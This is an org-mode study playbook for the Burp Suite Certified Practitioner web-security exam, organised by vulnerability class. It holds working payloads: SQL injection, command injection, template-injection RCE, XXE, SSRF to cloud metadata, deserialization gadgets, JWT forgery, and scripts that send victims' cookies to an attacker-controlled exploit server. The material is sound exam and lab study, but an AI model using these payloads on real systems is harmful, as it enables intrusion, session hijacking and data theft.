@@ -1,0 +1,389 @@
+#+TITLE: BSCP Playbook — Burp Suite Certified Practitioner, by Vuln Class & Stage
+#+AUTHOR: vincenzo113
+#+DATE: 2026-12-26
+#+OPTIONS: toc:3 num:t ^:nil
+#+STARTUP: showall
+
+# Companion to playbook.org (OSCP), same spirit: everything here is a technique
+# the BSCP exam or a PortSwigger Practitioner lab actually needs. Organised by
+# OBJECTIVE ("what am I trying to achieve on this app right now"), mapped to the
+# exam's three-stage shape. Payloads live inline; the exploit-server recipes and
+# a payload index are in the appendices.
+# Placeholders: $lab the lab/exam domain, $exploit the exploit-server URL,
+# $collab a Burp Collaborator subdomain, <carlos> the victim user.
+
+* Phase 0 — Exam shape & mindset
+#+begin_note
+The BSCP is 4 hours, *2 web apps*, each solved in *3 stages*:
+  1. authenticate / get a FOOTHOLD as a low-priv user,
+  2. ELEVATE to an admin (or another user),
+  3. read the admin-only secret / get RCE → read =/home/carlos/secret=.
+You need BOTH apps to pass. Each stage drops the key to the next, exactly like
+the AD boxes in playbook.org — treat every response as intel for the next move.
+The pass bar is "all three stages on both apps", so manage the clock: ~2h/app.
+#+end_note
+
+** The loop (per app)
+1. *Map* the app logged out, then as the given low-priv user (crawl + Burp).
+2. *Scan* with Burp Pro's scanner on the in-scope host — it's allowed and finds
+   the low-hanging bug that opens Stage 1. The scanner clears the easy win; you
+   chain the rest by hand.
+3. *Read every response as intel*: hidden fields, role IDs, usernames, stack
+   traces, =Server=/framework headers, comments, =/robots.txt=, JS source maps.
+4. *Chain*: Stage-1 foothold → find the privilege/user boundary → Stage-2 bug to
+   cross it → Stage-3 secret read or RCE.
+5. When stuck, change the *question*: not "is this exploitable" but "what does
+   this endpoint trust that it shouldn't".
+
+** Burp setup that saves exam time
+- Scope: add the lab host to *Target scope*, tick "show only in-scope" — keeps
+  Proxy history clean and lets the scanner run only where it should.
+- Learn the muscle memory: =Ctrl-R= (send to Repeater), =Ctrl-Shift-R= (switch to
+  Repeater), =Ctrl-I= (Intruder), =Ctrl-U= URL-encode selection in Repeater.
+- Keep the *access log* of the exploit server open in a tab (client-side bugs).
+- Turn Intercept OFF by default; work from Proxy history + Repeater.
+- Content discovery: right-click host → Engagement tools → Discover content.
+
+* Phase 1 — Recon & mapping
+** Objective: map content, roles and the trust boundaries
+#+begin_src text
+# browse the whole app as the low-priv user, then look for:
+/robots.txt  /sitemap.xml            # leaked paths
+GET /admin                            # the target of most access-control labs
+view-source + JS files                # endpoints, API routes, roleid fields
+Burp → Target → Site map → crawl       # passive map from browsing
+#+end_src
+Don't-miss checks on every app:
+- diff the app logged-OUT vs logged-IN vs (later) as admin — the delta is the
+  attack surface.
+- every form/JSON request: what fields does the *response* echo that the request
+  didn't send? (mass assignment, Phase 2).
+- note the framework from headers/errors (=X-Powered-By=, cookie names like
+  =session=/=PHPSESSID=, stack traces) — it decides the deserialization/SSTI path.
+
+* Phase 2 — Access control (the BSCP bread & butter)
+#+begin_note
+Most Stage-1/Stage-2 wins are broken access control: the server trusts the
+client for *who you are* or *what you may touch*. Four flavours to drill.
+#+end_note
+
+** Objective: reach /admin by escalating your role (mass assignment)
+#+begin_note
+*Mass assignment / autobinding.* The server binds every field of your JSON onto
+the user object with no allow-list, so a privileged field you were never meant
+to set is writable. The tell: the field appears in a RESPONSE (e.g. the profile/
+email-update reply echoes =roleid=), which reveals the backend field name — then
+you send it back in the REQUEST. The original request not containing it is
+irrelevant; the server accepts whatever keys arrive. Fix = allow-list bindable
+fields / separate input DTO from the entity.
+#+end_note
+#+begin_src http
+# 1) update email, observe the response echoes your role
+POST /my-account/change-email
+{"email":"x@x.com"}            → response: {"username":"wiener","email":"...","roleid":1}
+# 2) replay in Repeater with the privileged field injected
+{"email":"x@x.com","roleid":2}  → response shows "roleid":2  → now /admin loads
+#+end_src
+
+** Objective: horizontal access — reach another user's data (IDOR)
+#+begin_note
+*IDOR / insecure direct object reference.* An identifier in the request points
+straight at an object with no ownership check. Swap it. IDs aren't always
+numeric — GUIDs often leak elsewhere (a page, a review, an email), so hunt the
+ID first, then substitute it.
+#+end_note
+#+begin_src http
+GET /my-account?id=carlos            # swap your id for the victim's
+GET /download?filename=../carlos.txt  # IDOR over a filename
+GET /api/users/1337                   # increment / enumerate
+#+end_src
+
+** Objective: vertical access — unprotected or weakly-gated admin
+#+begin_src http
+GET /administrator-panel              # found via content discovery, not linked
+GET /admin  with header:  X-Custom-IP-Authorization: 127.0.0.1   # trusts a header
+GET /admin  with  X-Original-URL: /admin   (front-end allow-lists the path only)
+# role in a cookie/JWT you can edit → flip Admin=false to true
+#+end_src
+
+** Objective: multi-step / referer-based flaws
+#+begin_note
+Access control enforced only on *some* steps of a flow, or only by checking the
+=Referer= header. Do the final privileged step directly, or forge/omit =Referer=.
+#+end_note
+#+begin_src http
+POST /admin/upgrade   {"username":"wiener"}   # call the last step, skip the gate
+# or: keep a valid Referer: .../admin while hitting the action endpoint
+#+end_src
+
+* Phase 3 — Authentication
+** Objective: get in without the password
+#+begin_src text
+# username enumeration → then password brute (Burp Intruder, cluster bomb)
+#   discriminator = response LENGTH or a subtle wording diff, not status code
+# watch for: different error "Invalid username" vs "Invalid password"
+# account-lockout + timing oracle; 2FA bypass by skipping the /login2 step
+#+end_src
+#+begin_note
+Common BSCP auth bugs: brute-forcing with a moving success signal (match on
+size, not a string); 2FA where you can re-use the "verify" step for another
+user or skip straight to the post-2FA page; password-reset tokens that are
+predictable, leaked, or whose =username= param you can swap; "stay logged in"
+cookies that are =base64(username:md5(password))= — forge them.
+#+end_note
+#+begin_src text
+# stay-logged-in cookie forgery (offline)
+cookie = base64( "carlos" + ":" + md5(guessed_password) )
+# password reset: swap the account the token applies to
+POST /forgot-password?user=carlos   (token belongs to you, target is carlos)
+#+end_src
+
+* Phase 4 — Server-side injection
+** Objective: SQL injection
+#+begin_src sql
+-- login bypass
+' OR 1=1 --
+administrator'--
+-- UNION: match column count (ORDER BY n / UNION SELECT NULL,NULL...), find a
+-- string-friendly column, then exfil
+' UNION SELECT username, password FROM users--
+-- find the DB first (Oracle needs FROM dual; Postgres casts differ)
+' UNION SELECT NULL, @@version--                 -- MySQL/MSSQL
+' UNION SELECT NULL, banner FROM v$version--       -- Oracle
+-- blind: boolean then time-based
+' AND (SELECT SUBSTRING(password,1,1) FROM users WHERE username='administrator')='a
+' AND IF(1=1, SLEEP(5), 0)--                        -- MySQL time
+'||(SELECT CASE WHEN (1=1) THEN pg_sleep(5) ELSE pg_sleep(0) END)--  -- PG
+-- blind exfil out-of-band (Collaborator) when no visible/time channel
+#+end_src
+#+begin_note
+Let =sqlmap= do blind grinding once you've proven the injection by hand — but on
+the exam, hand-built UNION is faster for a visible channel. Always identify the
+DBMS first (version string / error / syntax that works): it decides string
+concat, comments, and the stacked-query options.
+#+end_note
+
+** Objective: OS command injection
+#+begin_src sh
+# inline, then blind (out-of-band or time)
+& whoami &
+; cat /home/carlos/secret ;
+| nslookup $collab                    # blind → Collaborator DNS hit
+& ping -c 10 127.0.0.1 &              # blind time delay
+# redirect blind output to a readable web path
+& whoami > /var/www/images/out.txt &
+#+end_src
+
+** Objective: SSTI (server-side template injection)
+#+begin_src text
+# fingerprint
+${7*7}  {{7*7}}  <%= 7*7 %>  #{7*7}
+{{7*'7'}}  → 7777777 (Jinja2)  |  49 then error (Twig/Freemarker differ)
+# Jinja2 RCE
+{{ self.__init__.__globals__.__builtins__.__import__('os').popen('id').read() }}
+# Freemarker (Java)
+<#assign ex="freemarker.template.utility.Execute"?new()>${ex("id")}
+#+end_src
+Identify the engine from the error/syntax, then pick the matching RCE gadget.
+
+** Objective: path traversal & file read
+#+begin_src text
+?filename=../../../../etc/passwd
+# bypasses: URL-encode (%2e%2e%2f), double-encode (%252e), null byte (%00),
+# absolute path, or start-with-base trick: /var/www/images/../../../etc/passwd
+#+end_src
+
+** Objective: XXE
+#+begin_src xml
+<?xml version="1.0"?>
+<!DOCTYPE x [ <!ENTITY xxe SYSTEM "file:///etc/passwd"> ]>
+<stockCheck><productId>&xxe;</productId></stockCheck>
+<!-- blind → out-of-band + error exfil via external DTD on the exploit server -->
+<!DOCTYPE x [ <!ENTITY % e SYSTEM "http://$exploit/evil.dtd"> %e; ]>
+#+end_src
+Hunt XML anywhere: =Content-Type: application/xml=, SOAP, SVG upload, or convert
+a JSON endpoint to XML by changing the Content-Type.
+
+** Objective: SSRF
+#+begin_src http
+POST /product/stock   stockApi=http://127.0.0.1/admin        # reach internal
+stockApi=http://169.254.169.254/latest/meta-data/iam/...     # cloud metadata
+# filter bypasses: http://127.1 , http://[::1] , http://localhost. ,
+#   @-trick http://expected-host@evil , URL-encode, redirect via your server
+stockApi=http://$collab                                       # blind → Collaborator
+#+end_src
+
+* Phase 5 — Client-side (needs the exploit server + a victim)
+#+begin_note
+Stage-3 on many exam apps is "make the admin (=carlos=) do something" or steal
+their session. These REQUIRE the exploit server: host the payload, "Deliver
+exploit to victim", then read the *access log* for the exfil. No visible result
+on your screen ≠ failure — check the log.
+#+end_note
+
+** Objective: XSS → act as / steal the victim
+#+begin_src html
+<!-- reflected/stored discovery: break out of the context first -->
+"><script>alert(1)</script>              <!-- HTML context -->
+'-alert(1)-'                              <!-- JS string context -->
+<!-- exfil the (non-HttpOnly) cookie to the exploit server access log -->
+<script>fetch('https://$exploit/c?'+document.cookie)</script>
+<!-- HttpOnly? don't steal the cookie — MAKE the victim act in their session -->
+<script>
+fetch('/my-account/change-email',{method:'POST',
+  headers:{'Content-Type':'application/json'},
+  body:'{"email":"attacker@evil.com"}',credentials:'include'});
+</script>
+#+end_src
+#+begin_note
+With =HttpOnly=, inherit the session via the victim's browser (CSRF-style fetch)
+instead of exfiltrating the cookie — the same lesson as the Embedded box in
+playbook.org. For an admin-creation/delete action, drive THAT endpoint.
+#+end_note
+
+** Objective: CSRF
+#+begin_src html
+<!-- host on exploit server, auto-submit in the victim's session -->
+<form action="https://$lab/my-account/change-email" method="POST">
+  <input name="email" value="attacker@evil.com">
+</form>
+<script>document.forms[0].submit()</script>
+<!-- defeat weak defences: empty/duplicated token, token not tied to session,
+     token in a predictable param, or method swap POST→GET -->
+#+end_src
+
+** Objective: CORS / clickjacking / WebSockets
+#+begin_src text
+# CORS: server reflects Origin + Allow-Credentials:true → read victim's data
+#   exploit page does a credentialed fetch to the API and posts the reply to you
+# Clickjacking: iframe the target, overlay a decoy, victim clicks the real action
+# WebSocket: tamper messages in Burp; XSS-over-WS or CSRF the WS handshake
+#+end_src
+
+* Phase 6 — Advanced / high-value classes
+** Objective: insecure deserialization
+#+begin_note
+Serialized blobs in cookies/params (PHP =O:4:...=, Java =rO0AB...= base64, Python
+pickle, Ruby). Tamper simple fields first (flip =admin=0= → =admin=1=); for RCE
+use a gadget chain. =ysoserial= for Java, phpggc for PHP.
+#+end_note
+#+begin_src text
+# PHP object tamper (session cookie is base64 of a PHP serialized object)
+O:4:"User":2:{s:8:"username";s:6:"carlos";s:5:"admin";b:1;}
+# Java gadget (ysoserial) when a known library is on the classpath
+java -jar ysoserial.jar CommonsCollections4 'curl $collab' | base64
+#+end_src
+
+** Objective: JWT attacks
+#+begin_src text
+# 1) alg:none  → strip the signature
+{"alg":"none"}.{"sub":"administrator"}.
+# 2) weak HMAC secret → crack & re-sign
+hashcat -m 16500 jwt.txt /usr/share/wordlists/rockyou.txt
+# 3) jwk/jku/kid injection: self-sign and point the header at your key /path
+#+end_src
+Burp extension "JWT Editor" does the signing/kid/jwk tricks in the UI.
+
+** Objective: prototype pollution
+#+begin_src text
+# client-side: ?__proto__[foo]=bar reflected into a sink
+# server-side (Node): JSON body {"__proto__":{"isAdmin":true}} merged unsafely
+# find the gadget (a prop the app reads later) then pollute it
+#+end_src
+
+** Objective: web cache poisoning / request smuggling
+#+begin_note
+Cache poisoning: an unkeyed input (header like =X-Forwarded-Host=) is reflected
+into a cached response → poison it for every user. Request smuggling: =CL.TE= /
+=TE.CL= desync between front-end and back-end → prepend a request to the next
+user's. Burp "HTTP Request Smuggler" automates detection.
+#+end_note
+#+begin_src http
+X-Forwarded-Host: $exploit            # then import a malicious script URL, cached
+# CL.TE smuggle skeleton (lengths must be exact):
+Content-Length: 6
+Transfer-Encoding: chunked
+
+0
+
+G                                      # prefixes the victim's next request
+#+end_src
+
+** Objective: GraphQL / API
+#+begin_src text
+# introspection reveals the whole schema
+{__schema{types{name fields{name}}}}
+# then: IDOR over node ids, mutation you shouldn't call, batched brute via aliases
+#+end_src
+
+* Phase 7 — Exam strategy & time management
+- *Budget ~2h per app*; if one stage stalls >25 min, scan again and move on, come
+  back. Partial progress on both apps beats one app fully done.
+- *Run the scanner early* on each in-scope host while you manually map — it finds
+  the Stage-1 bug on many apps.
+- *Every stage leaves a breadcrumb*: a username, an id, a role field, a token,
+  an internal URL. Write them down (a creds/ids table like the OSCP notes.org).
+- *Stage 3 target is usually* reading =/home/carlos/secret= (RCE/file read) or
+  deleting =carlos= / exfiltrating admin data (client-side). Know which class the
+  app points at before you dig.
+- *Don't fight HttpOnly* — inherit the session (fetch with credentials) instead.
+- *Check the exploit-server access log* before concluding a client-side payload
+  failed.
+
+* Appendix A — Exploit server recipes
+#+begin_note
+The exploit server is YOUR attacker infra inside the lab. Use it only when the
+attack needs a victim or out-of-band exfil (XSS delivery, CSRF, CORS, XXE OOB,
+clickjacking). Pure server-side bugs (SQLi, access control, path traversal,
+command injection you can see) never touch it.
+#+end_note
+- *Body* = the HTML/JS you serve. *Store* to save it, *View exploit* to test it
+  yourself, *Deliver exploit to victim* to make =carlos= open it.
+- *Access log* = incoming requests; this is where stolen cookies / blind hits
+  land. Keep it open in a tab.
+- Cookie-steal skeleton (non-HttpOnly):
+  #+begin_src html
+  <script>document.location='https://$exploit/log?c='+document.cookie</script>
+  #+end_src
+- For blind XXE/SSRF, host an =evil.dtd= on the exploit server and reference it.
+
+* Appendix B — Payload quick index
+#+begin_src text
+SQLi login      ' OR 1=1 --              SQLi union   ' UNION SELECT NULL,NULL--
+SSTI probe      ${7*7} {{7*7}} <%=7*7%>  XXE file     <!ENTITY xxe SYSTEM "file:///etc/passwd">
+XSS html        "><script>alert(1)</script>   XSS js   '-alert(1)-'
+CMDi            & whoami &  ; id ;  | nslookup $collab
+Path traversal  ../../../../etc/passwd   (+%2e %252e %00 encodings)
+SSRF            http://127.1  http://[::1]  http://x@169.254.169.254
+JWT             alg:none  /  hashcat -m 16500 (weak HMAC)
+Mass assign     add "roleid":2 to a JSON body that echoes roleid in its response
+#+end_src
+
+* Appendix C — Pitfalls (web edition)
+- *Brute/fuzz all-success* → the failure signal moved; match on response SIZE or
+  a stable word, use Intruder's "Grep - Extract", not a string that vanished.
+- *Context matters for XSS* → break out of the RIGHT context (HTML vs attribute
+  vs JS string vs URL) before the payload fires.
+- *HttpOnly cookie* → you cannot read it from JS; make the victim ACT instead.
+- *CSRF token not the only defence* → also check SameSite, Referer checks, and
+  whether the token is tied to the session (often it isn't).
+- *Blind everything* → if there's no visible/time channel, go out-of-band with
+  Collaborator (server-side) or the exploit-server access log (client-side).
+- *Identify the DBMS / template engine / framework FIRST* → it changes every
+  payload; guessing wastes exam minutes.
+- *Content-Type gates logic* → wrong/empty Content-Type can make the server
+  ignore your body (or switch a JSON endpoint to XML for XXE).
+- *The response is the oracle* → echoed fields (mass assignment), stack traces,
+  error wording, and timing differences are the discriminators you build on.
+
+* Appendix D — Prep plan (prerequisite to booking)
+- Work the *Web Security Academy learning paths* in order; complete EVERY
+  Apprentice + Practitioner lab (Expert labs are NOT needed for BSCP).
+- Prioritise: access control, authentication, SQLi, XSS, SSRF, SSTI, path
+  traversal, XXE, deserialization, JWT, business logic.
+- Do the *official practice exam* (unlimited retakes) repeatedly until you clear
+  both apps inside 4h.
+- Time Burp Pro's 30-day trial for the final push; the exam voucher ($99) never
+  expires once bought, so purchase, then book when ready.
+- For every lab, jot the FIX (allow-list, parameterised query, output encoding,
+  SSRF allow-list) — needed for secure-programming and AppSec interviews.
